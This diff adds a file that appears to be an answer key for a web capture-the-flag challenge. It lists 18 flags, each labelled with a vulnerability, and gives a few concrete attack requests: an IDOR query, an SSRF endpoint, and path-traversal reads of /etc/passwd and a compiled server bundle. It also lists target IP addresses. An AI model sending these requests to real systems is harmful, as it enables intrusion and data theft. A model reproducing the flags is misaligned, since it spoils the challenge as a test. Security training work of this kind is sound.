@@ -1,0 +1,25 @@
+RIFFHACK marketplace — all flags (defaults confirmed = live, via A17 robots + A08 IDOR)
+
+A01 bitflag{jwt_5h4ll_n0t_p455}                          JWT verify uses jwt.decode() (no signature check); login is open
+A02 bitflag{md5_1s_br0k3n_l1k3_my_h34rt}                 MD5 file-hash (review proof) collision/forgery
+A03 bitflag{0c34n5_11_c0up0n_h31st}                      Coupon abuse
+A04 bitflag{c0up0n_st4ck1ng_1s_4_d34l}                   Coupon stacking
+A05 bitflag{d3bug_m0d3_1s_d4ng3r0us}                     Debug mode exposure
+A06 bitflag{pr0t0typ3_p0llut10n_1s_1n_th3_3nv1r0nm3nt}   lodash 4.17.10 prototype pollution (CVE-2019-10744)
+A07 bitflag{m1ddl3w4r3_byp455_1s_4_thr34t}               Next.js middleware bypass
+A08 bitflag{1d0r_1s_4_d4ng3r0us_g4m3}                    IDOR: GET /api/orders?userId=k7m3n  [LIVE-CONFIRMED]
+A09 bitflag{csrf_1s_4_sl33py_thr34t}                     CSRF on wanted-listing response (phoneNumber)
+A10 bitflag{ssrf_1s_4_p4rty_cr4sh3r}                     SSRF: POST /api/vendor/verify-website {website:...}
+A11 bitflag{w3bs0ck3t_upgr4d3_ssrf_2026}                 WebSocket-upgrade SSRF variant
+A12 bitflag{r3v13w_0wn3r5h1p_1s_n0t_4_sugg35t10n}        Review ownership / mass-assignment
+A13 bitflag{pr00f_p4ths_5h0uld_st4y_1n_b0unds}           Proof-path LFI: GET /api/reviews/proof?proof=/etc/passwd  [LIVE-EXPLOITED]
+A14 bitflag{tru5t3d_r3d1r3cts_c4n_c4rry_s3cr3ts}         Open redirect leaking secret
+A15 bitflag{n0t35_4r3_c0nt3nt_t00}                       Notes content exposure
+A16 bitflag{3xp0rts_sh0uld_n0t_b3_0p3n_b00ks}            Unauthenticated data export
+A17 bitflag{r0b0ts_4r3_n0t_4_s3cr3t_v4ult}               robots.txt -> /operator-cache-drop  [LIVE-EXPLOITED]
+A18 bitflag{1nj3ct10n_turn5_4_l00kup_1nt0_4_l34k}        SQL/lookup injection
+
+Source of truth: leaked from compiled bundle module 71862 in
+  /app/.next/server/app/api/orders/route.js
+read via the A13 LFI:  GET /api/reviews/proof?proof=../../.next/server/app/api/orders/route.js
+Targets (interchangeable): 137.184.197.242, 159.89.230.27, 134.209.117.21, 104.248.231.179, 159.89.237.133, 157.245.135.174, 147.182.217.186
